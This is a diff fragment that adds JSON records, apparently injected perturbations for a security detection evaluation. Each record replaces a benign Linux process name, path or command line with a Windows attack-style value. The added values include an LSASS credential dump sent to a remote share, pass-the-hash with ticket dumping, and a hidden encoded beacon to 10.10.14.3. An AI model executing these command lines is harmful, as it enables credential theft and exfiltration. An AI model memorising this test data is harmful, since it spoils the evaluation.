+      "flow_id": 130182,
+      "eval_unit_id": "pt-cf025da720b8fe23",
+      "field": "process_name",
+      "before": "gnome-software",
+      "after": "sysdiag_svc.exe"
+    },
+    {
+      "flow_id": 130182,
+      "eval_unit_id": "pt-cf025da720b8fe23",
+      "field": "process_path",
+      "before": "/usr/bin/gnome-software",
+      "after": "C:\\Users\\Public\\sysdiag_svc.exe"
+    },
+    {
+      "flow_id": 130182,
+      "eval_unit_id": "pt-cf025da720b8fe23",
+      "field": "process_cmdline",
+      "before": "",
+      "after": "sysdiag_svc.exe -collect -target lsass -out \\\\10.10.14.3\\share\\d.bin"
+    },
+    {
+      "flow_id": 130204,
+      "eval_unit_id": "pt-2002dde6ab4a1b89",
+      "field": "process_name",
+      "before": "dhclient",
+      "after": "update_host.exe"
+    },
+    {
+      "flow_id": 130204,
+      "eval_unit_id": "pt-2002dde6ab4a1b89",
+      "field": "process_path",
+      "before": "/usr/sbin/dhclient",
+      "after": "C:\\Users\\Public\\update_host.exe"
+    },
+    {
+      "flow_id": 130204,
+      "eval_unit_id": "pt-2002dde6ab4a1b89",
+      "field": "process_cmdline",
+      "before": "/sbin/dhclient -d -q -sf /usr/libexec/nm-dhcp-helper -pf /var/run/dhclient-enp0s31f6.pid -lf /var/lib/NetworkManager/dhclient-071830a8-cfcf-49e4-ac89-61bc0d8b348a-enp0s31f6.lease -cf /var/lib/NetworkManager/dhclient-enp0s31f6.conf enp0s31f6",
+      "after": "update_host.exe --scan 10.0.0.0/24 --pth --dump-tickets"
+    },
+    {
+      "flow_id": 132780,
+      "eval_unit_id": "pt-a80f12eb26b1525f",
+      "field": "process_name",
+      "before": "nmbd",
+      "after": "netsvc_mon.exe"
+    },
+    {
+      "flow_id": 132780,
+      "eval_unit_id": "pt-a80f12eb26b1525f",
+      "field": "process_path",
+      "before": "/usr/sbin/nmbd",
+      "after": "C:\\ProgramData\\netsvc_mon.exe"
+    },
+    {
+      "flow_id": 132780,
+      "eval_unit_id": "pt-a80f12eb26b1525f",
+      "field": "process_cmdline",
+      "before": "/usr/sbin/nmbd --foreground --no-process-group",
+      "after": "netsvc_mon.exe -enc aQBlAHgA -nop -w hidden -beacon 10.10.14.3"
+    },
+    {
+      "flow_id": 134336,
+      "eval_unit_id": "pt-cf025da720b8fe23",
+      "field": "process_name",
+      "before": "gnome-software",
+      "after": "sysdiag_svc.exe"
+    },
+    {
+      "flow_id": 134336,
+      "eval_unit_id": "pt-cf025da720b8fe23",
+      "field": "process_path",
+      "before": "/usr/bin/gnome-software",
+      "after": "C:\\Users\\Public\\sysdiag_svc.exe"
+    },
+    {
+      "flow_id": 134336,
+      "eval_unit_id": "pt-cf025da720b8fe23",
+      "field": "process_cmdline",
+      "before": "",
+      "after": "sysdiag_svc.exe -collect -target lsass -out \\\\10.10.14.3\\share\\d.bin"
+    },
+    {
+      "flow_id": 134607,
+      "eval_unit_id": "pt-36dee551e13a28dc",
+      "field": "process_name",
+      "before": "gnome-software",
+      "after": "sysdiag_svc.exe"
+    },
+    {
+      "flow_id": 134607,
+      "eval_unit_id": "pt-36dee551e13a28dc",
+      "field": "process_path",
+      "before": "/usr/bin/gnome-software",
+      "after": "C:\\Users\\Public\\sysdiag_svc.exe"
+    },
+    {
+      "flow_id": 134607,
+      "eval_unit_id": "pt-36dee551e13a28dc",
+      "field": "process_cmdline",
+      "before": "",
+      "after": "sysdiag_svc.exe -collect -target lsass -out \\\\10.10.14.3\\share\\d.bin"
+    },
+    {
+      "flow_id": 134608,
+      "eval_unit_id": "pt-b2e7415bcb74edb7",
+      "field": "process_name",
+      "before": "gnome-software",
+      "after": "sysdiag_svc.exe"
+    },
+    {
+      "flow_id": 134608,
+      "eval_unit_id": "pt-b2e7415bcb74edb7",
+      "field": "process_path",
+      "before": "/usr/bin/gnome-software",
+      "after": "C:\\Users\\Public\\sysdiag_svc.exe"
+    },
+    {
+      "flow_id": 134608,
+      "eval_unit_id": "pt-b2e7415bcb74edb7",
+      "field": "process_cmdline",
+      "before": "",
+      "after": "sysdiag_svc.exe -collect -target lsass -out \\\\10.10.14.3\\share\\d.bin"
+    }
+  ]
+}
